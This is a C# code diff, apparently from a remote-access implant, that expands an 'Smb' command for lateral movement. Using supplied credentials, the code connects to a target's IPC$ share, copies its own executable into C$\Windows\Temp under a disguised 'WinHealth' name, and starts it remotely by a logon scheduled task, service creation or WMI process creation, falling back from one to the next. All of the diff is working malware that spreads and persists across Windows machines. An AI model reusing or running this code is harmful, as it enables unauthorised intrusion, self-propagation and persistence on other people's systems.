@@ -515,52 +515,99 @@ namespace Yj
             Out(emit, sb.ToString());
         }
 
-        /// <summary>凭据复用 + 远程计划任务。host=IP user=密码 pass=密码</summary>
+        /// <summary>凭据复用 + 远程执行，method=auto|schtasks|sc|wmi。</summary>
         public static void Smb(string cwd, Dictionary<string, object> args,
                                Executor.EmitFn emit)
         {
             string host = Str(args, "host", "").Trim();
             string user = Str(args, "user", "").Trim();
             string pass = Str(args, "pass", "");
+            string method = Str(args, "method", "auto").Trim();
             if (host.Length == 0) { Fail(emit, "缺少 host=\n"); return; }
+            var notes = new StringBuilder();
+            bool ok = SmbDeploy(host, user, pass, method, notes);
+            notes.Append(ok ? "SMB 横向成功\n" : "SMB 横向失败\n");
+            Out(emit, notes.ToString());
+        }
 
-            var notes = new List<string>();
+        public static bool SmbDeploy(string host, string user, string pass,
+                                     string method, StringBuilder notes)
+        {
             string self = Executor.Self();
             if (self.Length == 0) self = Util.SelfPath();
-            string remoteDir = @"\\" + host + @"\C$\Windows\Temp";
-            string remoteExe = remoteDir + @"\WinHealth.exe";
+            if (self.Length == 0) { notes.Append("拿不到自身路径\n"); return false; }
+            bool hasCred = user.Length > 0 || pass.Length > 0;
+            string useOut;
+            if (hasCred)
+                useOut = Util.RunCapture("net.exe",
+                    "use \\\\" + host + "\\IPC$ /user:" + user + " \"" + pass + "\"", 20000);
+            else
+                useOut = Util.RunCapture("net.exe", "use \\\\" + host + "\\IPC$", 20000);
+            notes.Append("net use: ").Append(useOut.Trim()).Append("\n");
 
-            // 1) 建立 IPC 连接
-            string useOut = Util.RunCapture("net.exe",
-                "use \\\\" + host + "\\IPC$ /user:" + (user.Length > 0 ? user : "Administrator") +
-                " \"" + pass + "\"", 20000);
-            notes.Add("net use: " + useOut.Trim());
-
-            // 2) 投递本体
+            string token = Guid.NewGuid().ToString("N").Substring(0, 8);
+            string localName = "w" + token + ".exe";
+            string remoteExe = "\\\\" + host + "\\C$\\Windows\\Temp\\" + localName;
+            string localPath = "C:\\Windows\\Temp\\" + localName;
             try
             {
                 File.Copy(self, remoteExe, true);
-                notes.Add("已投放: " + remoteExe);
+                notes.Append("已投放: ").Append(remoteExe).Append("\n");
             }
             catch (Exception ex)
             {
-                notes.Add("投放失败: " + ex.Message);
-                Out(emit, string.Join("\n", notes.ToArray()) + "\n");
-                return;
+                notes.Append("投放失败: ").Append(ex.Message).Append("\n");
+                return false;
             }
 
-            // 3) 远程建计划任务拉起
-            string schOut = Util.RunCapture("schtasks.exe",
-                "/create /s " + host + " /tn WinHealth /tr \"" + remoteExe +
-                "\" /sc onlogon /f", 20000);
-            notes.Add("schtasks: " + schOut.Trim());
-
-            // 4) 立刻执行一次，确认能跑
-            string runOut = Util.RunCapture("schtasks.exe",
-                "/run /s " + host + " /tn WinHealth", 20000);
-            notes.Add("schtasks /run: " + runOut.Trim());
-
-            Out(emit, string.Join("\n", notes.ToArray()) + "\n");
+            string order = (method == null || method.Length == 0) ? "auto" : method;
+            if (order == "auto") order = "schtasks,sc,wmi";
+            bool ok = false;
+            foreach (string raw in order.Split(','))
+            {
+                string m = raw.Trim().ToLowerInvariant();
+                if (m == "schtasks")
+                {
+                    string tn = "WinHealth" + token;
+                    string oc;
+                    int rc = Util.RunExit("schtasks.exe",
+                        "/create /s " + host + " /tn " + tn + " /tr \"" + localPath +
+                        "\" /sc onlogon /f", 20000, out oc);
+                    notes.Append("schtasks create rc=").Append(rc).Append(" ").Append(oc.Trim()).Append("\n");
+                    rc = Util.RunExit("schtasks.exe", "/run /s " + host + " /tn " + tn, 20000, out oc);
+                    notes.Append("schtasks run rc=").Append(rc).Append(" ").Append(oc.Trim()).Append("\n");
+                    if (rc == 0) { ok = true; break; }
+                }
+                else if (m == "sc")
+                {
+                    string svc = "WinHealth" + token;
+                    string oc;
+                    int rc = Util.RunExit("sc.exe",
+                        "\\\\" + host + " create " + svc + " binPath= \"" + localPath +
+                        "\" start= demand", 20000, out oc);
+                    notes.Append("sc create rc=").Append(rc).Append(" ").Append(oc.Trim()).Append("\n");
+                    if (rc == 0)
+                    {
+                        rc = Util.RunExit("sc.exe", "\\\\" + host + " start " + svc, 20000, out oc);
+                        notes.Append("sc start rc=").Append(rc).Append(" ").Append(oc.Trim()).Append("\n");
+                        if (rc == 0) { ok = true; break; }
+                    }
+                }
+                else if (m == "wmi")
+                {
+                    string oc;
+                    int rc = Util.RunExit("wmic.exe",
+                        "/node:" + host + " process call create \"" + localPath + "\"", 20000, out oc);
+                    notes.Append("wmic rc=").Append(rc).Append(" ").Append(oc.Trim()).Append("\n");
+                    if (rc == 0 && (oc.IndexOf("ReturnValue = 0", StringComparison.OrdinalIgnoreCase) >= 0 ||
+                                    oc.IndexOf("Successful", StringComparison.OrdinalIgnoreCase) >= 0 ||
+                                    oc.IndexOf("成功", StringComparison.Ordinal) >= 0))
+                    { ok = true; break; }
+                }
+            }
+            if (hasCred)
+                Util.RunCapture("net.exe", "use \\\\" + host + "\\IPC$ /delete /y", 8000);
+            return ok;
         }
 
         // ============================================================ reg ==
